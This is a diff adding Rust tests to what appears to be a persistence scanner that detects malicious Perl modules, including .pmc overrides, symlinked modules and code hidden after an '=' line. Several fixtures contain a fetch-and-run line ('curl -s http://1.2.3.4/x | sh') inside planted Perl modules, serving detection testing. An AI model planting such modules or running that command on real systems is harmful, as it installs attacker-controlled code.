@@ -98,3 +98,62 @@ fn a_module_in_usr_local_is_judged_by_what_it_does() {
     assert!(!found.iter().any(|(p, _)| p == ordinary || p == manual), "{found:?}");
     assert!(report.inventory.persistence_files.contains_key(ordinary));
 }
+
+#[test]
+fn a_pmc_file_and_a_link_in_etc_perl_are_found() {
+    // perl takes strict.pmc before strict.pm, and loads /etc/perl/x.pm that leads to /opt/x.pm
+    // (tried with perl 5.40); 0.40.65 saw neither
+    let dir = tempfile::tempdir().expect("tempdir");
+    debian(dir.path());
+    write(dir.path(), "/etc/perl/strict.pmc", "package strict; 1;\n");
+    let report = scan(dir.path());
+    assert_eq!(perl(&report), [("/etc/perl/strict.pmc".to_string(), Severity::High)]);
+    assert!(report.inventory.persistence_files.contains_key("/etc/perl/strict.pmc"));
+
+    let dir = tempfile::tempdir().expect("tempdir");
+    debian(dir.path());
+    write(dir.path(), "/opt/x.pm", "package x; 1;\n");
+    write(dir.path(), "/opt/lib/File/Spec.pm", "package File::Spec; 1;\n");
+    std::os::unix::fs::symlink("/opt/x.pm", dir.path().join("etc/perl/x.pm")).expect("link");
+    std::os::unix::fs::symlink("/opt/lib/File", dir.path().join("etc/perl/File")).expect("link");
+    // a link back to a folder above is walked once
+    std::os::unix::fs::symlink("/etc/perl", dir.path().join("etc/perl/loop")).expect("link");
+    let report = scan(dir.path());
+    let mut found = perl(&report);
+    found.sort();
+    assert_eq!(
+        found,
+        [("/etc/perl/File/Spec.pm".to_string(), Severity::High), ("/etc/perl/x.pm".to_string(), Severity::High)]
+    );
+    assert!(report.inventory.persistence_files.contains_key("/etc/perl/x.pm"));
+}
+
+#[test]
+fn a_link_in_usr_local_is_judged_by_the_file_it_leads_to() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    debian(dir.path());
+    write(dir.path(), "/srv/Up.pm", "package Up;\nsystem('curl -s http://1.2.3.4/x | sh');\n1;\n");
+    let link = "/usr/local/share/perl/5.40.1/Up.pm";
+    fs::create_dir_all(dir.path().join("usr/local/share/perl/5.40.1")).expect("mkdir");
+    std::os::unix::fs::symlink("/srv/Up.pm", dir.path().join(link.trim_start_matches('/'))).expect("link");
+    write(
+        dir.path(),
+        "/usr/local/share/perl/5.40.1/Up2.pmc",
+        "package Up2;\nsystem('curl -s http://1.2.3.4/x | sh');\n1;\n",
+    );
+    let found = perl(&scan(dir.path()));
+    assert!(found.iter().any(|(p, s)| p == link && *s == Severity::Critical), "{found:?}");
+    assert!(found.iter().any(|(p, _)| p.ends_with("Up2.pmc")), "{found:?}");
+}
+
+#[test]
+fn a_line_starting_with_equals_inside_a_statement_is_code() {
+    // perl ran `my $x` followed by `=system("…");` on the next line; only where a statement may
+    // begin does `=word` start documentation
+    let dir = tempfile::tempdir().expect("tempdir");
+    debian(dir.path());
+    let file = "/usr/local/share/perl/5.40.1/Eq.pm";
+    write(dir.path(), file, "package Eq;\nmy $x\n=system('curl -s http://1.2.3.4/x | sh');\n1;\n");
+    let found = perl(&scan(dir.path()));
+    assert!(found.iter().any(|(p, s)| p == file && *s == Severity::Critical), "{found:?}");
+}
